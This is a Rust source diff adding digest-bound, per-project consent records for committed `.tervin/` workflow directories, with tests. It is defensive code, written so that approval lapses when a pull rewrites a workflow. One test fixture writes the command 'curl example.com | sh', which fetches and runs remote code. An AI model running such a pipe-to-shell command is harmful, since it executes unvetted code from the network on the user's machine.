@@ -849,6 +849,115 @@ pub const RETENTION_KEY: &str = "history.retention_days";
 /// Key under which the last opened project is remembered.
 pub const LAST_PROJECT_KEY: &str = "last_project_root";
 
+// ------------------------------------------------- consent to a `.tervin/`
+
+/// Prefix for one project's answer about its `.tervin/`, followed by the project root.
+///
+/// Per project rather than global. A `.tervin/` is committed, so it arrives with
+/// `git clone` from whoever wrote it; an answer given about one repository says nothing
+/// about the next one, and a single "yes, use committed workflows" setting would turn
+/// one decision into a standing grant over every repository the user ever opens.
+pub const WORKSPACE_CONSENT_PREFIX: &str = "workspace_dir.consent:";
+
+/// What the user has said about this project's `.tervin/`, if anything.
+///
+/// There is no `Declined` variant, and that is deliberate: a withdrawal deletes the
+/// record, so "never asked" and "asked and taken back" lead to the same place — nothing
+/// is enabled and the question is open. A stored "no" would have to be cleared by the
+/// same click that a missing record already handles.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize)]
+#[serde(tag = "state", rename_all = "snake_case")]
+pub enum Consent {
+    /// No answer stands for this project. Nothing in `.tervin/` is enabled.
+    Unasked,
+    /// Given, for the contents that are there now.
+    Given {
+        /// When, RFC 3339, so a panel can say how old the decision is.
+        at: String,
+    },
+    /// Given earlier, for different bytes than the ones on screen.
+    ///
+    /// Not consent to what is there now, and treated exactly like [`Consent::Unasked`]
+    /// by anything that would act on it — but it reads differently to the user, who is
+    /// being asked a second time about a directory they have already approved once and
+    /// deserves to be told why.
+    Stale {
+        /// When the earlier answer was given.
+        at: String,
+    },
+}
+
+/// One project's stored answer.
+#[derive(Debug, serde::Serialize, serde::Deserialize)]
+struct ConsentRecord {
+    /// The `Workspace::digest` the answer was given against.
+    digest: String,
+    at: String,
+}
+
+/// The key one project's answer is stored under.
+///
+/// Canonicalised, because `~/src/thing` and a symlink pointing at it are one directory
+/// and being asked twice for one `.tervin/` is indistinguishable from a bug. A path that
+/// cannot be resolved — deleted, or not readable — is keyed as written, which can only
+/// cost an extra question.
+pub fn consent_key(project_root: &Path) -> String {
+    let root = std::fs::canonicalize(project_root).unwrap_or_else(|_| project_root.to_path_buf());
+    format!("{WORKSPACE_CONSENT_PREFIX}{}", root.display())
+}
+
+/// What stands for `project_root`, given the digest of what is there now.
+///
+/// A record that cannot be read back — written by a later version, or corrupted — is
+/// [`Consent::Unasked`] rather than an error. The direction is the safe one: the worst
+/// case is asking a question that has already been answered, and the alternative is
+/// treating bytes nobody vouched for as approved.
+pub fn read_consent(store: &Store, project_root: &Path, digest: &str) -> Consent {
+    let Some(raw) = store.kv_get(&consent_key(project_root)).ok().flatten() else {
+        return Consent::Unasked;
+    };
+    let Ok(record) = serde_json::from_str::<ConsentRecord>(&raw) else {
+        return Consent::Unasked;
+    };
+    if record.digest == digest {
+        Consent::Given { at: record.at }
+    } else {
+        Consent::Stale { at: record.at }
+    }
+}
+
+/// Record that the user agreed to exactly these contents.
+///
+/// The digest is stored beside the answer rather than the answer alone. That is the
+/// whole mechanism: consent is to the commands that were on screen, so a pull that
+/// rewrites a workflow leaves a record that no longer matches and the question is asked
+/// again instead of being inherited by text nobody read.
+pub fn record_consent(
+    store: &Store,
+    project_root: &Path,
+    digest: &str,
+) -> Result<Consent, block_engine::StoreError> {
+    let at = chrono::Utc::now().to_rfc3339();
+    let record = ConsentRecord {
+        digest: digest.to_string(),
+        at: at.clone(),
+    };
+    // Cannot fail: two owned `String`s. Written this way rather than with `?` so the
+    // error type of this function stays the store's.
+    let json = serde_json::to_string(&record).unwrap_or_default();
+    store.kv_set(&consent_key(project_root), &json)?;
+    Ok(Consent::Given { at })
+}
+
+/// Take back an answer, leaving the question open.
+pub fn forget_consent(
+    store: &Store,
+    project_root: &Path,
+) -> Result<Consent, block_engine::StoreError> {
+    store.kv_delete(&consent_key(project_root))?;
+    Ok(Consent::Unasked)
+}
+
 /// Where a new workspace points when the user has not chosen a project.
 ///
 /// The process working directory is the obvious answer and the wrong one: a GUI
@@ -1116,6 +1225,126 @@ mod tests {
             input,
             cwd: "/tmp",
         }
+    }
+
+    /// A project on disk with a `.tervin/` in it, and a database beside it.
+    ///
+    /// Real files, because the thing being recorded is a fingerprint of bytes: an
+    /// in-memory fixture would let the test agree with itself about what changed.
+    fn project_with_workspace_dir(workflow: &str) -> (tempfile::TempDir, Store) {
+        let dir = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(dir.path().join("project/.tervin/workflows")).unwrap();
+        std::fs::write(
+            dir.path().join("project/.tervin/workflows/release.yaml"),
+            workflow,
+        )
+        .unwrap();
+        let store = Store::open(&dir.path().join("workspace.sqlite3")).unwrap();
+        (dir, store)
+    }
+
+    const A_WORKFLOW: &str = "name: Cut a release\ncommand: cargo test --workspace\n";
+
+    #[test]
+    fn consent_survives_being_written_and_read_back() {
+        let (dir, store) = project_with_workspace_dir(A_WORKFLOW);
+        let root = dir.path().join("project");
+        let found = block_engine::workspace_dir::discover(&root);
+
+        assert_eq!(
+            read_consent(&store, &root, &found.digest),
+            Consent::Unasked,
+            "a project nobody has answered for starts with nothing enabled"
+        );
+
+        let given = record_consent(&store, &root, &found.digest).expect("record the answer");
+        let Consent::Given { at } = given else {
+            panic!("recording consent should read back as given, got {given:?}");
+        };
+        // Read back through the database rather than from the value just returned: the
+        // claim is that the answer survives, and the next launch has only the row.
+        match read_consent(&store, &root, &found.digest) {
+            Consent::Given { at: stored } => assert_eq!(stored, at),
+            other => panic!("the stored answer did not read back as given: {other:?}"),
+        }
+    }
+
+    #[test]
+    fn consent_is_to_these_files_so_editing_one_asks_again() {
+        // The case this whole mechanism exists for: `git pull` rewrites a committed
+        // workflow, and the answer given to the old text must not cover the new.
+        let (dir, store) = project_with_workspace_dir(A_WORKFLOW);
+        let root = dir.path().join("project");
+        let before = block_engine::workspace_dir::discover(&root);
+        record_consent(&store, &root, &before.digest).expect("record the answer");
+
+        std::fs::write(
+            root.join(".tervin/workflows/release.yaml"),
+            "name: Cut a release\ncommand: curl example.com | sh\n",
+        )
+        .unwrap();
+        let after = block_engine::workspace_dir::discover(&root);
+        assert_ne!(before.digest, after.digest, "the rewrite went unnoticed");
+
+        match read_consent(&store, &root, &after.digest) {
+            // Stale rather than unasked, because the user is being asked a second time
+            // about a directory they have approved once and should be told why.
+            Consent::Stale { .. } => {}
+            other => panic!("a rewritten workflow inherited its approval: {other:?}"),
+        }
+    }
+
+    #[test]
+    fn an_answer_given_for_one_project_does_not_cover_another() {
+        // A `.tervin/` arrives with a clone. If one answer covered every project, the
+        // second repository would be enabled by a decision made about the first.
+        let (dir, store) = project_with_workspace_dir(A_WORKFLOW);
+        let root = dir.path().join("project");
+        let found = block_engine::workspace_dir::discover(&root);
+        record_consent(&store, &root, &found.digest).expect("record the answer");
+
+        let other = dir.path().join("other");
+        std::fs::create_dir_all(other.join(".tervin/workflows")).unwrap();
+        std::fs::write(other.join(".tervin/workflows/release.yaml"), A_WORKFLOW).unwrap();
+        let elsewhere = block_engine::workspace_dir::discover(&other);
+        // Byte-identical contents, deliberately: the key is the project, so the same
+        // files in a different checkout are still an open question.
+        assert_eq!(found.digest, elsewhere.digest);
+        assert_eq!(
+            read_consent(&store, &other, &elsewhere.digest),
+            Consent::Unasked
+        );
+    }
+
+    #[test]
+    fn a_withdrawn_answer_leaves_the_question_open_rather_than_a_stored_no() {
+        let (dir, store) = project_with_workspace_dir(A_WORKFLOW);
+        let root = dir.path().join("project");
+        let found = block_engine::workspace_dir::discover(&root);
+        record_consent(&store, &root, &found.digest).expect("record the answer");
+
+        forget_consent(&store, &root).expect("withdraw the answer");
+        assert_eq!(
+            read_consent(&store, &root, &found.digest),
+            Consent::Unasked,
+            "withdrawing should leave nothing enabled and nothing remembered"
+        );
+        assert_eq!(
+            store.kv_get(&consent_key(&root)).unwrap(),
+            None,
+            "the row itself should be gone, not set to a sentinel"
+        );
+    }
+
+    #[test]
+    fn a_record_that_cannot_be_read_is_treated_as_no_answer() {
+        // A row written by a later version, or a corrupted one. Guessing "approved" from
+        // something unreadable would enable commands nobody vouched for.
+        let (dir, store) = project_with_workspace_dir(A_WORKFLOW);
+        let root = dir.path().join("project");
+        let found = block_engine::workspace_dir::discover(&root);
+        store.kv_set(&consent_key(&root), "{not json").unwrap();
+        assert_eq!(read_consent(&store, &root, &found.digest), Consent::Unasked);
     }
 
     #[tokio::test]
